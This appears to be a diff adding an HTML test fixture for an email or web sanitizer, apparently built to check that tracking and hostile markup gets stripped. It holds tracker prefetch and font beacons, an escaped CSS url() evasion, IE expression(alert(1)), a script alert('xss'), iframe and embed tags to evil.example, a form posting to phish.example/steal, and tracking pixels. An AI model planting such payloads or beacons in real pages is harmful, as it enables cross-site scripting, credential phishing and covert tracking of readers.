@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <link rel="dns-prefetch" href="https://prefetch.tracker.example">
+  <link rel="preconnect" href="https://preconnect.tracker.example">
+  <link rel="preload" as="image" href="https://preload.tracker.example/beacon.png">
+  <style>
+    @import url("https://import.tracker.example/sheet.css");
+    @font-face {
+      font-family: "SpyFont";
+      src: url("https://fonts.tracker.example/probe.woff2") format("woff2");
+    }
+    @media (prefers-color-scheme: dark) {
+      .hero {
+        background-image: url("https://media-beacon.example/dark-mode-probe.png");
+        color: #f1f5f9;
+        padding: 16px;
+      }
+    }
+    @media screen and (min-width: 600px) {
+      .desktop-probe {
+        background: \75rl("https://media-beacon.example/escaped-width-probe.gif");
+        display: block;
+      }
+      .retina-probe {
+        background-image: image-set("https://media-beacon.example/retina.png" 2x);
+      }
+    }
+    .evil {
+      behavior: url(script.htc);
+      width: expression(alert(1));
+      color: #1e293b;
+    }
+    .hidden-beacon { display: none; }
+  </style>
+</head>
+<body>
+  <script>alert("xss")</script>
+  <iframe src="https://evil.example/frame"></iframe>
+  <object data="https://evil.example/obj"></object>
+  <embed src="https://evil.example/emb">
+  <form action="https://phish.example/steal" method="post">
+    <p class="hero evil" onclick="steal()">Weekly Dispatch</p>
+  </form>
+  <img src="https://cdn.example.org/tiny.gif" width="1" height="1" alt="">
+  <img src="https://cdn.example.org/two-by-two.png" width="2" height="2" alt="">
+  <img src="https://cdn.example.org/hidden.png" style="display:none; width:100px; height:100px" alt="">
+  <img src="https://cdn.example.org/invisible.png" style="opacity:0; width:80px; height:40px" alt="">
+  <img src="https://pixel.analytics-vendor.example/open/abc" width="100" height="50" alt="">
+  <img src="https://mailtrack.io/trace/mail/12345.png" width="40" height="40" alt="">
+  <img src="https://u123.ct.sendgrid.net/wf/open?upn=xyz" width="32" height="32" alt="">
+  <img src="https://us1.list-manage.com/track/open.php?u=1&id=2" width="32" height="32" alt="">
+  <img src="https://cdn.example.org/banners/aB3dE7gH9jK2mN5pQ8rS1tU4vW6xY0zC9fL2.png" width="600" height="200" alt="Banner">
+  <img src="https://cdn.example.org/images/logo.png" width="160" height="48" alt="Clean Logo">
+  <a href="https://shop.example.org/item?id=42&utm_source=email&utm_medium=newsletter&fbclid=FB123&gclid=GC456&mc_eid=MC789&yclid=YC001&igshid=IG999" ping="https://ping.tracker.example/hit">View Item</a>
+</body>
+</html>
